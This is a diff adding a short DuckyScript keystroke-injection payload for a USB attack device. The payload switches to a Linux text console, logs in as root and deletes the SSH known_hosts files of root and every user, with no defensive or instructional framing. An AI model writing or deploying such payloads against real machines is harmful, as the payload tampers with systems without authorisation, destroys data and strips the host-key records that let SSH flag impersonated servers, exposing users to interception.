@@ -1,0 +1,7 @@
+CTRL ALT F2
+DELAY 1000
+STRING root
+ENTER
+DELAY 500
+STRING rm -f /home/*/.ssh/known_hosts /root/.ssh/known_hosts
+ENTER
